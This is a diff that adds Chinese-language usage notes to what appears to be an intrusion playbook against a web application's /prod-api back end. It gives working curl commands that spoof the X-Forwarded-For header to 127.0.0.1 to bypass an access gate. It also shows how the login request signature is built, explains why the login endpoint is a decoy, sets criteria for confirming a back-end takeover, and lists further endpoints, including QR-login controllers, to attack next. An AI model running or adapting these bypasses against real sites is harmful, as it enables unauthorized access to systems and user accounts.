@@ -1,0 +1,31 @@
+## 用法
+
+### A. 过闸自检 + 绕过
+```bash
+# 基线（多半是 500 非法请求）
+curl -s --noproxy '*' https://TARGET/prod-api/ \
+ -H "Visitorid: $(openssl rand -hex 16)" -H "Scheme: https:" -H "Timestamp: $(date +%s%3N)" \
+ -H "Referer: https://TARGET/" -H "Origin: https://TARGET"
+# 绕过（判据：code 200 且 data.value == 伪造成 IP）
+curl -s --noproxy '*' https://TARGET/prod-api/ -H "X-Forwarded-For: 127.0.0.1" ...同上四头
+```
+- 只认 X-Forwarded-For；X-Real-IP / Client-IP 单独无效（Client-IP 需与 XFF 同值才见效）。
+- 过闸后 login/ticket、登录、getInfo、getRouters 等全部 /prod-api 路径均可到达业务层。
+
+### B. 登录接口是诱饵（务必做阴性对照）
+```python
+# body: {"username":"任意","password":b64(md5("任意")),"googleCode":"","uuid":"","safeStr":md5(unix秒)}
+# sign = md5(reverse(concat(values)) + "@")；头 Login-Ticket: <ticket>
+```
+- admin/admin123、错误口令、乃至不存在的用户名，全部返回同一 body：`{"code":200,"msg":"登录成功！","data":{"value":"ok"}}`。
+- 响应只 Set-Cookie timestamp/secret；前端契约要求 data.user + data.authorization（写入 localStorage['Authorization']，再以 Authorization 头发送），二者均无 ⇒ 客户端也按失败处理。
+- 拿该 secret cookie（或 Authorization: <secret>）打 /prod-api/getInfo、/getRouters 恒 401「请重新登录」。
+
+### C. 判定口径
+- 「500 非法请求」= 出口闸门（假阴性），先加 XFF 复测；
+- 「401 请重新登录」= 业务鉴权层，说明确实没有会话；
+- 只有登录响应出现 data.authorization 或带它 getInfo 回 roles/permissions 才算后台接管。
+
+## 未测残留（交给后续）
+- `/prod-api/login/link/:userId/:auth`：挂载 GET 校验 10 位 auth，提交 POST 到同路径需 password+googleCode，成功后同样写 localStorage。
+- `/prod-api/api/alipay/{init-login,start-polling,check-qr-status,get-cookies,close-login}` 扫码登录控制器族（同栈克隆站曾被证免鉴权且 userId 可控），xdp 上未验证。
